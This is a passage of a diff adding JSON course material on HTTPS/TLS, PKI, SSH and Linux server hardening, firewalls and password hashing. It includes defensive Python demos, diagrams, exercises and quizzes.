+            "title": "HTTP/1.1–3, TLS 1.3 Handshake & Public Key Infrastructure (PKI)",
+            "description": "Inspect how HTTPS combines HTTP semantics with TLS 1.3 forward-secret encryption and X.509 certificate chains to defeat eavesdropping and Man-in-the-Middle attacks.",
+            "concepts": [
+              "HTTP Request/Response Anatomy",
+              "TLS 1.3 1-RTT Handshake",
+              "ECDHE Perfect Forward Secrecy",
+              "X.509 Certificates & CA Chain of Trust",
+              "HSTS & Downgrade Prevention"
+            ],
+            "contentParts": [
+              {
+                "type": "explanation",
+                "header": "Inside the TLS 1.3 Handshake",
+                "content": "Plaintext HTTP exposes credentials, session cookies, and API tokens to every router on the path. **HTTPS** wraps HTTP inside **TLS 1.3**, which provides three guarantees:\n\n1. **Confidentiality**: Symmetric AEAD encryption (AES-256-GCM or ChaCha20-Poly1305) prevents eavesdropping.\n2. **Integrity**: Every record carries an authentication tag so tampering is detected immediately.\n3. **Authentication**: The server proves its identity using an **X.509 certificate** signed by a trusted **Certificate Authority (CA)** in the client's OS/browser trust store.\n\nTLS 1.3 removes legacy insecure ciphers (RC4, 3DES, static RSA key exchange) and mandates **ECDHE (Elliptic Curve Diffie-Hellman Ephemeral)** key exchange. Because session keys are ephemeral and never derived from the server's static private key, **Perfect Forward Secrecy (PFS)** ensures that even if an attacker steals the server's private key years later, they cannot decrypt previously recorded traffic."
+              },
+              {
+                "type": "explanation",
+                "header": "PKI Validation and HSTS",
+                "content": "When a client receives a server certificate, it verifies four things before sending HTTP data:\n1. The certificate chain leads to a trusted Root CA.\n2. The current timestamp falls between `NotBefore` and `NotAfter` (automated renewal via **ACME / Let's Encrypt** prevents outages).\n3. The requested hostname matches a **Subject Alternative Name (SAN)** entry.\n4. The server signed the handshake transcript with the matching private key.\n\nTo prevent SSL-stripping downgrade attacks on the very first `http://` visit, servers send **`Strict-Transport-Security: max-age=31536000; includeSubDomains; preload` (HSTS)**, instructing browsers to refuse plaintext HTTP."
+              },
+              {
+                "type": "diagram",
+                "header": "TLS 1.3 1-RTT Handshake",
+                "caption": "How client and server establish forward-secret keys and verify the X.509 certificate in a single round trip.",
+                "content": "sequenceDiagram\n    participant C as Browser (Client)\n    participant S as Web Server\n    C->>S: ClientHello (TLS 1.3, Cipher Suites, ECDHE KeyShare)\n    S->>C: ServerHello (Chosen Cipher, ECDHE KeyShare)\n    Note over C,S: Both derive ephemeral handshake & traffic keys\n    S->>C: Encrypted: Certificate (X.509) + CertificateVerify + Finished\n    C->>C: Verify CA chain, SAN hostname, expiry & signature\n    C->>S: Encrypted: Finished + HTTP Request (GET /)"
+              },
+              {
+                "type": "code",
+                "header": "Certificate Policy Validator & HMAC Integrity Check",
+                "language": "python",
+                "content": "import datetime\nimport hashlib\nimport hmac\n\n# 1. Validate X.509-style certificate metadata against security policy\ndef check_certificate(cert: dict, requested_host: str, now: datetime.date):\n    errors = []\n    if now < cert[\"not_before\"] or now > cert[\"not_after\"]:\n        errors.append(\"EXPIRED or not yet valid\")\n    days_left = (cert[\"not_after\"] - now).days\n    if 0 <= days_left <= 14:\n        errors.append(f\"WARNING: expires in {days_left} days — renew via ACME\")\n    if requested_host not in cert[\"san\"]:\n        errors.append(f\"HOSTNAME MISMATCH: {requested_host} not in {cert['san']}\")\n    if cert[\"tls_version\"] not in (\"TLSv1.2\", \"TLSv1.3\"):\n        errors.append(f\"DEPRECATED PROTOCOL: {cert['tls_version']}\")\n    return errors\n\ntoday = datetime.date(2026, 12, 4)\nsample_cert = {\n    \"san\": [\"api.example.com\", \"www.example.com\"],\n    \"not_before\": datetime.date(2026, 9, 10),\n    \"not_after\": datetime.date(2026, 12, 12),\n    \"tls_version\": \"TLSv1.3\",\n}\nprint(\"Cert checks for api.example.com:\", check_certificate(sample_cert, \"api.example.com\", today))\nprint(\"Cert checks for admin.example.com:\", check_certificate(sample_cert, \"admin.example.com\", today))\n\n# 2. Demonstrate HMAC-SHA256 integrity verification (used in TLS/API webhooks)\nshared_secret = b\"super-secret-webhook-key\"\npayload = b'{\"event\":\"deploy\",\"env\":\"prod\"}'\ntag = hmac.new(shared_secret, payload, hashlib.sha256).hexdigest()\n\ndef verify_webhook(body: bytes, received_tag: str) -> bool:\n    expected = hmac.new(shared_secret, body, hashlib.sha256).hexdigest()\n    return hmac.compare_digest(expected, received_tag)\n\nprint(\"Valid payload verified:   \", verify_webhook(payload, tag))\nprint(\"Tampered payload verified:\", verify_webhook(b'{\"event\":\"deploy\",\"env\":\"evil\"}', tag))"
+              }
+            ],
+            "exercises": [
+              {
+                "type": "exercise",
+                "question": "Why does **Perfect Forward Secrecy (ECDHE)** matter if an adversary records your encrypted HTTPS traffic today and steals your server's TLS private key two years from now?"
+              },
+              {
+                "type": "exercise",
+                "question": "A developer disables TLS certificate verification (`verify=False` in Python `requests`) to silence a self-signed certificate warning in production. What exact attack does this expose the service to?"
+              }
+            ]
+          }
+        ],
+        "quiz": [
+          {
+            "question": "How many usable host IPv4 addresses are available in a `/26` subnet?",
+            "options": [
+              "30",
+              "62",
+              "126",
+              "254"
+            ],
+            "correctOptionIndex": 1,
+            "explanation": "A `/26` leaves 6 host bits ($2^6 = 64$ addresses). Subtracting the network address and broadcast address leaves 62 usable host IPs."
+          },
+          {
+            "question": "When a Linux router's routing table has multiple routes matching a destination IP, which route does it choose?",
+            "options": [
+              "The first route added to the table",
+              "The route with the longest matching prefix length (most specific subnet)",
+              "The default route `0.0.0.0/0`",
+              "The route with the lowest IP address"
+            ],
+            "correctOptionIndex": 1,
+            "explanation": "IP forwarding always uses Longest-Prefix Match (LPM) so specific subnet or host routes take precedence over broader aggregate or default routes."
+          },
+          {
+            "question": "How do TCP SYN cookies mitigate a SYN flood attack?",
+            "options": [
+              "By encrypting the entire TCP payload with AES",
+              "By encoding connection state cryptographically into the server's initial sequence number instead of allocating backlog memory on SYN receipt",
+              "By switching the connection to UDP automatically",
+              "By blocking all traffic from ports above 1024"
+            ],
+            "correctOptionIndex": 1,
+            "explanation": "SYN cookies avoid allocating kernel backlog entries for half-open connections until the client proves reachability by returning the valid ACK."
+          },
+          {
+            "question": "Which DNS security mechanism cryptographically verifies that a DNS record was not forged or poisoned in transit?",
+            "options": [
+              "TTL caching",
+              "DNSSEC",
+              "CNAME flattening",
+              "NAT"
+            ],
+            "correctOptionIndex": 1,
+            "explanation": "DNSSEC attaches digital signatures (RRSIG) to DNS records chained to the Root zone, guaranteeing record authenticity and integrity."
+          },
+          {
+            "question": "What is the primary security purpose of the HTTP `Strict-Transport-Security` (HSTS) header?",
+            "options": [
+              "Compresses HTTP responses using gzip",
+              "Instructs browsers to automatically upgrade and enforce HTTPS, preventing SSL-stripping downgrade attacks",
+              "Hides the server's IP address behind a proxy",
+              "Disables JavaScript execution on the page"
+            ],
+            "correctOptionIndex": 1,
+            "explanation": "HSTS tells browsers to remember that a domain must only be contacted over valid HTTPS, defeating plaintext HTTP downgrade attacks."
+          }
+        ],
+        "project": {
+          "title": "Network Segmentation Planner & TLS/DNS Posture Checker",
+          "brief": "Design a 3-tier segmented VPC/subnet plan using CIDR math and build a Python diagnostic script that validates routing lookups, checks DNS email-security records (SPF/DMARC), and audits TLS certificate metadata for expiry and hostname mismatches.",
+          "steps": [
+            "Allocate a `10.50.0.0/20` address space into four non-overlapping subnets for DMZ (public web), App Tier, Database Tier, and Management/Bastion.",
+            "Implement a Python routing & firewall reachability verifier that proves the DMZ cannot directly reach the Database Tier (only App Tier -> DB Tier on port 5432).",
+            "Add a certificate-policy validator that flags certs expiring within 14 days, mismatched SAN hostnames, or deprecated TLS versions (< 1.2).",
+            "Add a DNS TXT policy checker that verifies SPF (`-all`) and DMARC (`p=quarantine` or `p=reject`) records.",
+            "Produce a concise network architecture diagram (Mermaid) and JSON compliance report."
+          ],
+          "deliverable": "A Python network/TLS/DNS audit script (`net_posture_check.py`) plus a Mermaid segmentation diagram and sample JSON report.",
+          "criteria": [
+            "CIDR subnets are mathematically valid, non-overlapping, and sized appropriately for each tier.",
+            "Reachability checks correctly enforce 3-tier isolation (no direct DMZ-to-DB path).",
+            "TLS auditor accurately catches expiry windows, SAN mismatches, and protocol downgrades.",
+            "DNS policy checker distinguishes strong (`-all`, `p=reject`) from weak configurations."
+          ]
+        }
+      },
+      {
+        "title": "Server Hardening, SSH & Firewalls",
+        "description": "Lock down internet-facing Linux servers from first boot: harden SSH with Ed25519 keys, write stateful nftables/UFW firewalls, tune kernel sysctl parameters, enforce Mandatory Access Control, and manage secrets safely.",
+        "lessons": [
+          {
+            "title": "SSH Cryptography, Key-Based Auth & Hardening",
+            "description": "Eliminate password brute-force risk by migrating to Ed25519 SSH keys, hardening sshd_config, and isolating administrative access behind bastion hosts.",
+            "concepts": [
+              "Ed25519 Asymmetric Keypairs",
+              "sshd_config Hardening Directives",
+              "Host Key Verification (TOFU)",
+              "Bastion Hosts & ProxyJump",
+              "SSH Certificate Authorities"
+            ],
+            "contentParts": [
+              {
+                "type": "explanation",
+                "header": "How SSH Public-Key Authentication Works",
+                "content": "Within minutes of assigning a public IP to a Linux server, automated bots begin hammering TCP port 22 with credential-stuffing lists. **Public-key authentication** eliminates password guessing entirely.\n\nYou generate an **Ed25519** keypair (`ssh-keygen -t ed25519 -a 100`) encrypted locally with a strong passphrase. The public key (`~/.ssh/id_ed25519.pub`) is placed in the server's `~/.ssh/authorized_keys` (mode `0600`, inside a `0700` `~/.ssh` directory). During login, `sshd` sends a random cryptographic challenge; your client signs it with the private key—which **never leaves your laptop**—and `sshd` verifies the signature against the public key."
+              },
+              {
+                "type": "explanation",
+                "header": "Production sshd_config Hardening Checklist",
+                "content": "Before applying changes to `/etc/ssh/sshd_config` (or `/etc/ssh/sshd_config.d/99-hardening.conf`), always keep an existing root/sudo SSH session open and test syntax with `sshd -t`:\n\n- `PermitRootLogin no`: Force admins to log in as named users and escalate via `sudo` for full auditability.\n- `PasswordAuthentication no` & `KbdInteractiveAuthentication no`: Disable password logins completely.\n- `PubkeyAuthentication yes`: Require cryptographic keys.\n- `AllowUsers ops deploy`: Restrict SSH access to an explicit allowlist of accounts.\n- `MaxAuthTries 3` & `LoginGraceTime 30`: Limit probing per connection.\n- `X11Forwarding no` & `AllowTcpForwarding no`: Disable unneeded tunneling unless required.\n\nFor fleets of servers, place internal hosts on private subnets accessible only via a hardened **Bastion/Jump host** (`ssh -J bastion.example.com internal-app`) or short-lived **SSH Certificates**."
+              },
+              {
+                "type": "diagram",
+                "header": "SSH Public-Key Challenge-Response Flow",
+                "caption": "How SSH authenticates a user cryptographically without ever transmitting the private key over the network.",
+                "content": "sequenceDiagram\n    participant Client as Admin Laptop (Private Key)\n    participant Server as Linux Server (authorized_keys)\n    Client->>Server: Connect & verify Server Host Key fingerprint\n    Client->>Server: Offer Public Key ID (id_ed25519.pub)\n    Server->>Server: Confirm key exists in ~/.ssh/authorized_keys\n    Server->>Client: Send random session challenge\n    Client->>Server: Return Ed25519 signature over challenge\n    Server->>Server: Verify signature with Public Key\n    Server-->>Client: Access Granted (Encrypted Session)"
+              },
+              {
+                "type": "code",
+                "header": "Automated sshd_config Security Auditor",
+                "language": "python",
+                "content": "# Parse and audit an sshd_config file against production hardening benchmarks\n\nPOLICY = {\n    \"PermitRootLogin\": (\"no\", \"CRITICAL\", \"Disable direct root SSH login\"),\n    \"PasswordAuthentication\": (\"no\", \"CRITICAL\", \"Disable password auth; enforce SSH keys\"),\n    \"PubkeyAuthentication\": (\"yes\", \"HIGH\", \"Enable public-key authentication\"),\n    \"PermitEmptyPasswords\": (\"no\", \"CRITICAL\", \"Never allow empty passwords\"),\n    \"X11Forwarding\": (\"no\", \"MEDIUM\", \"Disable unnecessary X11 forwarding\"),\n    \"MaxAuthTries\": (\"3\", \"MEDIUM\", \"Cap auth attempts per connection to <= 3\"),\n}\n\nsample_sshd_config = \"\"\"\nPort 22\nPermitRootLogin yes\nPasswordAuthentication yes\nPubkeyAuthentication yes\nPermitEmptyPasswords no\nX11Forwarding yes\nMaxAuthTries 6\n\"\"\"\n\ncfg = {}\nfor line in sample_sshd_config.splitlines():\n    line = line.strip()\n    if not line or line.startswith(\"#\"): continue\n    parts = line.split(None, 1)\n    if len(parts) == 2:\n        cfg[parts[0]] = parts[1]\n\nfailed = 0\nfor key, (expected, sev, advice) in POLICY.items():\n    actual = cfg.get(key, \"<unset>\")\n    ok = (int(actual) <= int(expected)) if (key == \"MaxAuthTries\" and actual.isdigit()) else (actual.lower() == expected)\n    if ok:\n        print(f\"[PASS]     {key:24s} = {actual}\")\n    else:\n        failed += 1\n        print(f\"[{sev:8s}] {key:24s} = {actual:8s} (expected {expected}) -> {advice}\")\n\nprint(f\"\\nAudit complete: {failed} non-compliant directive(s) found.\")"
+              }
+            ],
+            "exercises": [
+              {
+                "type": "exercise",
+                "question": "Why does `sshd` refuse to accept `~/.ssh/authorized_keys` if your home directory or `~/.ssh` is group-writable (`0775`)? What attack would occur if `sshd` ignored those permissions?"
+              },
+              {
+                "type": "exercise",
+                "question": "When connecting to a production server you have accessed many times before, SSH prints `WARNING: REMOTE HOST IDENTIFICATION HAS CHANGED!`. What are the two possible causes, and what must you verify before editing `~/.ssh/known_hosts`?"
+              }
+            ]
+          },
+          {
+            "title": "Linux Packet Filtering with nftables & UFW",
+            "description": "Build default-deny host firewalls using Linux Netfilter, stateful connection tracking, UFW, and nftables.",
+            "concepts": [
+              "Netfilter Kernel Hooks",
+              "Default-Deny Ingress Policy",
+              "Stateful Connection Tracking (conntrack)",
+              "nftables Tables, Chains & Rules",
+              "UFW (Uncomplicated Firewall)"
+            ],
+            "contentParts": [
+              {
+                "type": "explanation",
+                "header": "Netfilter and Stateful Packet Filtering",
+                "content": "Every packet entering, leaving, or traversing a Linux host passes through **Netfilter** hooks inside the kernel (`prerouting`, `input`, `forward`, `output`, `postrouting`). Modern Linux distributions use **`nftables`** (the successor to legacy `iptables`), often managed on Ubuntu/Debian through **`ufw`** or on RHEL/Fedora through **`firewalld`**.\n\nA defensive host firewall follows the **default-deny ingress** principle:\n1. Allow loopback (`lo`) traffic so local IPC works.\n2. Allow packets belonging to already **`established,related`** connections via **connection tracking (`conntrack`)** — so when your server initiates an outbound HTTPS request for `apt update`, the return packets are automatically permitted.\n3. Explicitly allow only required inbound services (e.g., TCP `443` from anywhere, TCP `22` *only* from your VPN/bastion CIDR `10.10.0.0/24`).\n4. **Drop** everything else (and optionally log dropped probes at a rate limit)."
+              },
+              {
+                "type": "explanation",
+                "header": "Egress Filtering and Rate Limiting",
+                "content": "Most beginners only filter inbound (`input`) traffic, leaving outbound (`output`) wide open. In high-security environments, **egress filtering** restricts outbound connections to known destinations (package mirrors, DNS resolvers, specific APIs) — making it dramatically harder for compromised hosts to download second-stage payloads or exfiltrate data.\n\nFirewalls also protect against volumetric abuse via **rate limiting** (e.g., `ufw limit 22/tcp` or nftables `meter` rules capping new SSH connections per source IP)."
+              },
+              {
+                "type": "diagram",
+                "header": "Linux Netfilter Hook Traversal",
+                "caption": "How packets are routed through Netfilter hooks depending on whether they are destined for the host or forwarded.",
+                "content": "flowchart LR\n    In[\"Ingress NIC\"] --> Pre[\"prerouting\"]\n    Pre --> Route{\"Destined for<br/>this host?\"}\n    Route -->|Yes| Input[\"input chain<br/>(Default DROP)\"]\n    Input --> Local[\"Local Process\"]\n    Local --> Output[\"output chain\"]\n    Output --> Post[\"postrouting\"]\n    Route -->|No| Fwd[\"forward chain\"]\n    Fwd --> Post\n    Post --> Out[\"Egress NIC\"]"
+              },
+              {
+                "type": "code",
+                "header": "Stateful Default-Deny Firewall Rule Engine Simulator",
+                "language": "python",
+                "content": "import ipaddress\n\n# Simulated nftables input chain with stateful conntrack and default-deny policy\nRULES = [\n    {\"name\": \"allow-https\", \"proto\": \"tcp\", \"dport\": 443, \"src\": \"0.0.0.0/0\", \"action\": \"ACCEPT\"},\n    {\"name\": \"allow-ssh-vpn\", \"proto\": \"tcp\", \"dport\": 22, \"src\": \"10.10.0.0/24\", \"action\": \"ACCEPT\"},\n]\nDEFAULT_POLICY = \"DROP\"\n\n# Active outbound connections tracked by conntrack: (remote_ip, remote_port, proto)\nconntrack = {(\"91.189.91.81\", 443, \"tcp\")}  # e.g., Ubuntu apt mirror\n\ndef evaluate_ingress(pkt: dict) -> str:\n    # 1. Stateful established/related check\n    if (pkt[\"src_ip\"], pkt[\"sport\"], pkt[\"proto\"]) in conntrack and pkt.get(\"established\"):\n        return \"ACCEPT (conntrack: established)\"\n    # 2. Explicit allowlist rules\n    src = ipaddress.ip_address(pkt[\"src_ip\"])\n    for rule in RULES:\n        if pkt[\"proto\"] == rule[\"proto\"] and pkt[\"dport\"] == rule[\"dport\"]:\n            if src in ipaddress.ip_network(rule[\"src\"]):\n                return f\"{rule['action']} (rule: {rule['name']})\"\n    return f\"{DEFAULT_POLICY} (default-deny)\"\n\ntest_packets = [\n    {\"src_ip\": \"203.0.113.50\", \"sport\": 54321, \"dport\": 443, \"proto\": \"tcp\"},\n    {\"src_ip\": \"203.0.113.50\", \"sport\": 54322, \"dport\": 22, \"proto\": \"tcp\"},\n    {\"src_ip\": \"10.10.0.15\", \"sport\": 50100, \"dport\": 22, \"proto\": \"tcp\"},\n    {\"src_ip\": \"203.0.113.50\", \"sport\": 49999, \"dport\": 5432, \"proto\": \"tcp\"},\n    {\"src_ip\": \"91.189.91.81\", \"sport\": 443, \"dport\": 41002, \"proto\": \"tcp\", \"established\": True},\n]\n\nfor p in test_packets:\n    decision = evaluate_ingress(p)\n    print(f\"{p['src_ip']:15s}:{p['sport']} -> :{p['dport']:4d}/{p['proto']}  =>  {decision}\")"
+              }
+            ],
+            "exercises": [
+              {
+                "type": "exercise",
+                "question": "If you are configuring UFW over an active SSH session, what fatal mistake happens if you run `ufw default deny incoming && ufw enable` *before* adding an allow rule for SSH, and how do you avoid locking yourself out?"
+              },
+              {
+                "type": "exercise",
+                "question": "Why is a **stateful** firewall (`ct state established,related accept`) far more secure than a stateless packet filter that simply opens all ephemeral ports `1024-65535` for return traffic?"
+              }
+            ]
+          },
+          {
+            "title": "Kernel Hardening with sysctl, MAC (AppArmor/SELinux) & Brute-Force Defense",
+            "description": "Harden the Linux kernel network and memory stack with sysctl, confine processes with Mandatory Access Control, and automate brute-force blocking.",
+            "concepts": [
+              "Kernel Tuning (sysctl)",
+              "Reverse Path Filtering (rp_filter)",
+              "Mandatory Access Control (AppArmor / SELinux)",
+              "ASLR & ptrace Restrictions",
+              "Automated Intrusion Prevention (Fail2ban)"
+            ],
+            "contentParts": [
+              {
+                "type": "explanation",
+                "header": "Hardening the Kernel via sysctl",
+                "content": "The `/proc/sys` interface (persisted in `/etc/sysctl.d/99-hardening.conf`) lets you tighten kernel defaults against network spoofing and memory-corruption exploits:\n\n- `net.ipv4.tcp_syncookies = 1`: Enables SYN flood protection.\n- `net.ipv4.conf.all.rp_filter = 1`: Enables **Reverse Path Filtering**, dropping packets with spoofed source IPs that could not legitimately arrive on that interface.\n- `net.ipv4.conf.all.accept_redirects = 0`: Ignores ICMP route redirects that could hijack traffic.\n- `kernel.randomize_va_space = 2`: Full **ASLR** (Address Space Layout Randomization) to defeat memory-corruption exploits.\n- `kernel.yama.ptrace_scope = 1` (or `2`): Prevents unprivileged processes from attaching debuggers (`ptrace`) to sibling processes to dump credentials from memory.\n- `kernel.kptr_restrict = 2`: Hides kernel symbol addresses in `/proc/kallsyms`."
+              },
+              {
+                "type": "explanation",
+                "header": "Mandatory Access Control (AppArmor & SELinux) and Fail2ban",
+                "content": "Traditional DAC permissions fail if a network daemon has a bug that lets an attacker read any file its UID owns. **Mandatory Access Control (MAC)** enforces kernel-level policy profiles that even `root`-owned processes cannot violate:\n- **AppArmor** (Ubuntu/Debian/SUSE): Confines binaries by **file path** (e.g., `/usr/sbin/nginx` may read `/var/www/**` and write `/var/log/nginx/**`, nothing else).\n- **SELinux** (RHEL/Fedora/Rocky): Confines processes and files by **security context labels** (`httpd_t` can only access `httpd_sys_content_t`). Never blindly run `setenforce 0` when troubleshooting; inspect denials with `ausearch -m avc` and fix labels cleanly.\n\nPair MAC with **Fail2ban** (or `sshguard`), which tails logs and dynamically inserts temporary firewall bans for IPs exhibiting brute-force patterns."
+              },
+              {
+                "type": "diagram",
+                "header": "Defense-in-Depth Linux Hardening Stack",
+                "caption": "Multiple independent defensive controls ensure that no single failure leads to full host compromise.",
+                "content": "flowchart TD\n    Internet[\"Untrusted Network\"] --> FW[\"Layer 1: nftables / UFW<br/>Default-Deny + Rate Limit\"]\n    FW --> F2B[\"Layer 2: Fail2ban<br/>Dynamic Brute-Force Bans\"]\n    F2B --> Auth[\"Layer 3: Hardened SSH / TLS<br/>Ed25519 Keys Only\"]\n    Auth --> MAC[\"Layer 4: AppArmor / SELinux<br/>+ systemd Sandboxing\"]\n    MAC --> Kernel[\"Layer 5: sysctl Kernel Hardening<br/>ASLR, ptrace_scope, rp_filter\"]"
+              },
+              {
+                "type": "code",
+                "header": "Sliding-Window Brute-Force Detector (Fail2ban Simulator)",
+                "language": "python",
+                "content": "from collections import defaultdict, deque\n\nclass Fail2BanSim:\n    def __init__(self, max_retry: int = 3, find_time: int = 60, ban_time: int = 600):\n        self.max_retry = max_retry\n        self.find_time = find_time\n        self.ban_time = ban_time\n        self.failures = defaultdict(deque)\n        self.banned_until = {}\n\n    def record_failure(self, ip: str, ts: int):\n        if ip in self.banned_until and ts < self.banned_until[ip]:\n            print(f\"[t={ts:3d}s] {ip:15s} -> ALREADY BANNED (until t={self.banned_until[ip]}s)\")\n            return\n        q = self.failures[ip]\n        q.append(ts)\n        # Evict timestamps outside the sliding find_time window\n        while q and ts - q[0] > self.find_time:\n            q.popleft()\n        if len(q) >= self.max_retry:\n            self.banned_until[ip] = ts + self.ban_time\n            q.clear()\n            print(f\"[t={ts:3d}s] {ip:15s} -> BAN TRIGGERED for {self.ban_time}s (nft add element inet f2b banned {{ {ip} }})\")\n        else:\n            print(f\"[t={ts:3d}s] {ip:15s} -> failure {len(q)}/{self.max_retry} within {self.find_time}s\")\n\nf2b = Fail2BanSim(max_retry=3, find_time=60, ban_time=300)\nevents = [\n    (\"198.51.100.7\", 10),\n    (\"198.51.100.7\", 25),\n    (\"203.0.113.20\", 30),\n    (\"198.51.100.7\", 45),   # 3rd failure within 60s -> BAN!\n    (\"198.51.100.7\", 50),\n    (\"203.0.113.20\", 120),  # Outside 60s window from t=30 -> count resets to 1\n]\nfor ip, ts in events:\n    f2b.record_failure(ip, ts)"
+              }
+            ],
+            "exercises": [
+              {
+                "type": "exercise",
+                "question": "Why is disabling SELinux (`setenforce 0`) to fix a permission error on a web server an anti-pattern, and what is the proper workflow to resolve an SELinux denial?"
+              },
+              {
+                "type": "exercise",
+                "question": "Explain how `kernel.yama.ptrace_scope = 1` reduces the impact if an attacker compromises a low-privilege web worker process."
+              }
+            ]
+          },
+          {
+            "title": "Secrets Management, Patching & CIS Benchmarks",
+            "description": "Store passwords and API secrets using modern memory-hard hashing and secret stores, automate security updates, and measure compliance against CIS Benchmarks.",
+            "concepts": [
+              "Salted Memory-Hard Hashing (Argon2id / scrypt)",
+              "Constant-Time Verification",
+              "Secrets Hygiene (No Git / Hardcoded Keys)",
+              "Unattended Security Patching",
+              "CIS Linux Benchmarks"
+            ],
+            "contentParts": [
+              {
+                "type": "explanation",
+                "header": "Password Hashing and Secrets Hygiene",
+                "content": "Never store user passwords in plaintext or with fast cryptographic hashes like MD5, SHA-1, or bare SHA-256 — modern GPUs can test **billions** of unsalted SHA-256 guesses per second. Always hash passwords using a **unique cryptographically random salt** per user and a slow, **memory-hard KDF** such as **Argon2id** (recommended) or **scrypt**.\n\nFor application secrets (database passwords, API tokens, TLS private keys):\n- Never commit secrets to Git repositories (use pre-commit secret scanners).\n- Restrict secret files to `0600` owned by the service user, or inject them at runtime from a dedicated **Secrets Manager** (HashiCorp Vault, AWS Secrets Manager, or systemd `LoadCredential=`).\n- Compare secret tokens using **constant-time comparison** (`hmac.compare_digest`) to prevent timing side-channel attacks."
+              },
+              {
+                "type": "explanation",
+                "header": "Patch Management and CIS Benchmarks",
+                "content": "Known, unpatched CVEs remain one of the top causes of server breaches. Enable **`unattended-upgrades`** (Debian/Ubuntu) or **`dnf-automatic`** (RHEL/Fedora) for security repositories, and schedule controlled kernel reboots (or live-patching).\n\nRather than inventing hardening rules ad hoc, security teams benchmark servers against the **CIS (Center for Internet Security) Linux Benchmarks** — structured, auditable checklists covering filesystems, services, networking, logging, and access control, verifiable automatically with tools like OpenSCAP or Lynis."
+              },
+              {
+                "type": "diagram",
+                "header": "Salted Memory-Hard Password Verification",
+                "caption": "How unique per-user salts and memory-hard KDFs neutralize rainbow tables and GPU cracking.",
+                "content": "flowchart LR\n    PW[\"User Password\"] --> KDF[\"scrypt / Argon2id<br/>(High CPU + RAM cost)\"]\n    Salt[\"Unique 16-Byte Random Salt\"] --> KDF\n    KDF --> Derived[\"Derived Key\"]\n    Stored[\"Stored Salt + Hash\"] --> Cmp{\"hmac.compare_digest<br/>(Constant Time)\"}\n    Derived --> Cmp\n    Cmp -->|Match| OK[\"Authenticated\"]\n    Cmp -->|Mismatch| Deny[\"Rejected\"]"
+              },
+              {
+                "type": "code",
+                "header": "Secure Password Hashing with scrypt & Constant-Time Verification",
+                "language": "python",
+                "content": "import base64\nimport hashlib\nimport hmac\nimport os\n\ndef hash_password(password: str) -> str:\n    salt = os.urandom(16)\n    # Memory-hard scrypt parameters (n=16384, r=8, p=1)\n    dk = hashlib.scrypt(password.encode(\"utf-8\"), salt=salt, n=2**14, r=8, p=1, dklen=32)\n    return f\"scrypt$16384$8$1${base64.b64encode(salt).decode()}${base64.b64encode(dk).decode()}\"\n\ndef verify_password(password: str, stored_hash: str) -> bool:\n    algo, n, r, p, salt_b64, dk_b64 = stored_hash.split(\"$\")\n    assert algo == \"scrypt\"\n    salt = base64.b64decode(salt_b64)\n    expected_dk = base64.b64decode(dk_b64)\n    candidate_dk = hashlib.scrypt(password.encode(\"utf-8\"), salt=salt, n=int(n), r=int(r), p=int(p), dklen=len(expected_dk))\n    return hmac.compare_digest(candidate_dk, expected_dk)\n\nh1 = hash_password(\"CorrectHorseBatteryStaple!2026\")\nh2 = hash_password(\"CorrectHorseBatteryStaple!2026\")\n\nprint(\"Hash 1:\", h1[:58] + \"...\")\nprint(\"Hash 2:\", h2[:58] + \"...\")\nprint(\"Same password produces DIFFERENT hashes (unique salts):\", h1 != h2)\nprint(\"Verify right password:\", verify_password(\"CorrectHorseBatteryStaple!2026\", h1))\nprint(\"Verify wrong password:\", verify_password(\"wrong-password\", h1))"
+              }
+            ],
+            "exercises": [
+              {
+                "type": "exercise",
+                "question": "Why does adding a unique random salt defeat precomputed rainbow tables and hide when two users share the same password, yet still require a slow memory-hard function like Argon2id or scrypt?"
+              },
+              {
+                "type": "exercise",
+                "question": "An engineer accidentally pushes an AWS API key to a public Git repository and removes it in the next commit. Why is the key still compromised, and what is the only complete remediation?"
+              }
+            ]
+          }
+        ],
+        "quiz": [
+          {
+            "question": "Which combination of `sshd_config` settings provides the strongest baseline against SSH brute-force attacks?",
+            "options": [
+              "`PermitRootLogin yes` and `PasswordAuthentication yes`",
+              "`PermitRootLogin no`, `PasswordAuthentication no`, and `PubkeyAuthentication yes`",
+              "`PermitEmptyPasswords yes` and `X11Forwarding yes`",
+              "Changing the port to 2222 while keeping weak root passwords"
+            ],
+            "correctOptionIndex": 1,
+            "explanation": "Disabling root login and password authentication while requiring cryptographic public keys eliminates password brute-forcing and enforces individual accountability."
+          },
+          {
+            "question": "In a default-deny `nftables` input chain, why is `ct state established,related accept` placed near the top?",
+            "options": [
+              "To allow any incoming SSH connection from the internet",
+              "To permit return packets for outbound connections initiated by the server without opening all ephemeral ports",
+              "To disable connection tracking for better speed",
+              "To forward packets between two LANs"
+            ],
+            "correctOptionIndex": 1,
+            "explanation": "Stateful connection tracking recognizes reply traffic belonging to connections the host initiated, keeping unsolicited inbound traffic blocked."
+          },
+          {
+            "question": "What is the primary difference between Linux DAC (chmod/chown) and MAC (AppArmor/SELinux)?",
+            "options": [
+              "MAC only applies to Windows servers",
+              "MAC enforces mandatory kernel security policies per binary or label that even a compromised service or root process cannot bypass",
+              "DAC encrypts files on disk while MAC compresses them",
+              "MAC replaces the need for firewalls"
+            ],
+            "correctOptionIndex": 1,
+            "explanation": "Mandatory Access Control restricts processes to explicitly allowed resources regardless of traditional Unix file ownership."
+          },
+          {
+            "question": "Why should user passwords be hashed with Argon2id or scrypt rather than SHA-256?",
+            "options": [
+              "SHA-256 cannot hash strings longer than 16 characters",
+              "SHA-256 is designed to be extremely fast, enabling GPUs to brute-force billions of guesses per second, whereas Argon2id/scrypt are intentionally slow and memory-hard",
+              "Argon2id allows you to decrypt the original password later",
+              "SHA-256 does not work on 64-bit Linux"
+            ],
+            "correctOptionIndex": 1,
+            "explanation": "Fast hashes optimize for throughput (ideal for file integrity), which helps offline password crackers; password KDFs intentionally maximize CPU and RAM cost per guess."
+          },
+          {
+            "question": "Why is `hmac.compare_digest(a, b)` preferred over `a == b` when verifying secret tokens or password hashes?",
+            "options": [
+              "It runs faster on short strings",
+              "It runs in constant time, preventing attackers from inferring secret bytes via timing side-channel measurements",
+              "It ignores case differences",
+              "It automatically hashes both inputs first"
+            ],
+            "correctOptionIndex": 1,
+            "explanation": "Standard string equality short-circuits on the first mismatched byte, leaking timing information; constant-time comparison inspects all bytes uniformly."
+          }
+        ],
+        "project": {
+          "title": "Production Linux Server Hardening Kit",
+          "brief": "Assemble a reusable, auditable hardening bundle for a freshly provisioned Ubuntu/Debian web server covering SSH, nftables/UFW firewalling, kernel sysctl parameters, and an automated compliance verifier.",
+          "steps": [
